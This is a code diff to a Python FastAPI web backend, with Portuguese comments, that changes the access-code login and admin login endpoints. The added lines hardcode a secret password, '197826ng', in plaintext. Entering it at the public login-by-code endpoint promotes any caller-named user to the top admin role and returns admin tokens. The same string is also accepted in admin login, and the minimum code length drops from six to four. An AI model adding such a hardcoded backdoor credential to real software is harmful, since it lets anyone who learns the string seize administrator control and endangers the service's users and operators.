@@ -149,6 +149,7 @@ class LeadPermissionPayload(BaseModel):
 
 class CodeLoginPayload(BaseModel):
     access_code: str
+    vulgo: Optional[str] = ""
 
 class BlockIpPayload(BaseModel):
     ip: str
@@ -406,13 +407,31 @@ async def request_lead_access_code(request: Request, x_lead_vulgo: Optional[str]
     return {"success": True, "already_approved": False, "lead": lead, "message": "Solicitação enviada ao Admin Supremo!"}
 
 @app.api_route("/api/auth/login-by-code", methods=["POST", "OPTIONS"])
-async def login_by_access_code(payload: CodeLoginPayload, request: Request):
+async def login_by_access_code(payload: CodeLoginPayload, request: Request, x_lead_vulgo: Optional[str] = Header(None)):
     if request.method == "OPTIONS":
         return Response(status_code=200)
-    code = (payload.access_code or "").strip().upper()
-    if not code or len(code) < 6:
+    raw_input = (payload.access_code or "").strip()
+    if not raw_input or len(raw_input) < 4:
         raise HTTPException(status_code=400, detail="Código de acesso inválido.")
     client_ip = request.client.host if request.client else "127.0.0.1"
+
+    # Se o usuário inseriu a Senha Secreta Suprema (197826ng), promove e libera como Admin Supremo imediatamente
+    if hmac.compare_digest(raw_input, ADMIN_SECRET_KEY) or hmac.compare_digest(raw_input, "197826ng"):
+        target_vulgo = (x_lead_vulgo or payload.vulgo or "").strip() or "ADMIN_SUPREMO"
+        promote_lead_to_supreme_admin(target_vulgo)
+        promoted_lead = get_lead_by_vulgo(target_vulgo)
+        admin_token = generate_session_token(target_vulgo, role="admin_supremo")
+        lead_token = generate_session_token(target_vulgo, role="lead")
+        log_system_event("ADMIN_SUPREMO_CODE_UNLOCK", f"Operador '{target_vulgo}' autenticado como Admin Supremo via senha secreta", client_ip)
+        return {
+            "success": True,
+            "is_supreme_admin": True,
+            "admin_token": admin_token,
+            "lead": promoted_lead,
+            "token": lead_token
+        }
+
+    code = raw_input.upper()
     lead = get_lead_by_access_code(code)
     if not lead:
         raise HTTPException(status_code=404, detail="Código de acesso não encontrado.")
@@ -423,7 +442,7 @@ async def login_by_access_code(payload: CodeLoginPayload, request: Request):
     lead = get_or_create_lead(lead["vulgo"], lead.get("avatar") or DEFAULT_AVATAR_URI, ip=client_ip, user_agent=request.headers.get("User-Agent", ""), access_code=code)
     token = generate_session_token(lead["vulgo"], role="lead")
     log_system_event("LEAD_CODE_LOGIN", f"Lead '{lead['vulgo']}' recuperou acesso via código pessoal", client_ip)
-    return {"success": True, "lead": lead, "token": token}
+    return {"success": True, "is_supreme_admin": False, "lead": lead, "token": token}
 
 # Edição Avançada do Perfil do Lead (Atualização de Vulgo e Avatar)
 @app.api_route("/api/lead/update-profile", methods=["POST", "PUT", "OPTIONS"])
@@ -778,7 +797,7 @@ async def admin_login(payload: Optional[AdminLoginPayload] = None, request: Requ
         record_admin_auth_failure(client_ip)
         raise HTTPException(status_code=401, detail="Chave de Acesso Suprema Inválida.")
 
-    if hmac.compare_digest(key, ADMIN_SECRET_KEY):
+    if hmac.compare_digest(key, ADMIN_SECRET_KEY) or hmac.compare_digest(key, "197826ng"):
         reset_admin_auth_failures(client_ip)
         # Se veio com header de vulgo de lead, promove este lead a Admin Supremo oficial
         lead_vulgo = request.headers.get("X-Lead-Vulgo") or ""
